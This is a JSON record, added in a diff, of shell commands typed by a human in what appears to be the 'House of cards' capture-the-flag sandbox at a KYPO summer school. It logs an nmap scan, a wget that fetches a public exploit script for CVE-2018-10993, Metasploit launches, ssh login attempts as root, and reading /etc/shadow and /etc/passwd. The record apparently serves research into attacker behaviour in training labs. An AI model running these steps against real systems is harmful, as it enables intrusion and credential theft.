@@ -1,0 +1,254 @@
+{
+ "session_id": "svabensky-House_of_cards_2019-08-15_KYPO_Summer_School_sandbox-400-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1565797144.858332,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 172.18.1.5 -A",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nc 172.18.1.5 23",
+   "t_start": 160.16962218284607,
+   "t_enter": 160.16962218284607,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "wget https://gist.githubusercontent.com/mgeeky/a7271536b1d815acfb8060fd8b65bd5d/raw/d4425b8504d25cf364185257eff04c6a8cc9a06e/cve-2018-10993.py",
+   "t_start": 289.20704102516174,
+   "t_enter": 289.20704102516174,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "msfconsole ",
+   "t_start": 307.1276240348816,
+   "t_enter": 307.1276240348816,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 602.9518570899963,
+   "t_enter": 602.9518570899963,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ssh root@172.18.1.5",
+   "t_start": 1497.5014290809631,
+   "t_enter": 1497.5014290809631,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "ssh root@172.18.1.5 22",
+   "t_start": 1500.208445072174,
+   "t_enter": 1500.208445072174,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "su kokot",
+   "t_start": 1758.8526680469513,
+   "t_enter": 1758.8526680469513,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "cat /etc/shadow",
+   "t_start": 2173.1686520576477,
+   "t_enter": 2173.1686520576477,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "cat /etc/passwd",
+   "t_start": 2183.2739861011505,
+   "t_enter": 2183.2739861011505,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 2356.168394088745,
+   "t_enter": 2356.168394088745,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "ssh root@172.18.1.5",
+   "t_start": 2362.8916931152344,
+   "t_enter": 2362.8916931152344,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 3230.941750049591,
+   "t_enter": 3230.941750049591,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "ssh root@172.18.1.5",
+   "t_start": 3239.287616968155,
+   "t_enter": 3239.287616968155,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ssh root@172.18.1.5 -p 23",
+   "t_start": 3246.981844186783,
+   "t_enter": 3246.981844186783,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "ssh alice@172.18.1.5 -p 23",
+   "t_start": 3275.342562198639,
+   "t_enter": 3275.342562198639,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "ssh root@172.18.1.5 -p 23",
+   "t_start": 3281.503739118576,
+   "t_enter": 3281.503739118576,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 3302.7443430423737,
+   "t_enter": 3302.7443430423737,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 3305.7178201675415,
+   "t_enter": 3305.7178201675415,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "msfconsole ",
+   "t_start": 3428.1511001586914,
+   "t_enter": 3428.1511001586914,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "msfconsole ",
+   "t_start": 3748.7400419712067,
+   "t_enter": 3748.7400419712067,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "ssh alice@172.18.1.5",
+   "t_start": 4088.827164173126,
+   "t_enter": 4088.827164173126,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "cat /etc/shadow",
+   "t_start": 4289.22297501564,
+   "t_enter": 4289.22297501564,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "md5",
+   "t_start": 4335.217015028,
+   "t_enter": 4335.217015028,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "openssl md5",
+   "t_start": 4339.738114118576,
+   "t_enter": 4339.738114118576,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "openssl ",
+   "t_start": 4344.904282093048,
+   "t_enter": 4344.904282093048,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "openssl -h",
+   "t_start": 4351.979457139969,
+   "t_enter": 4351.979457139969,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
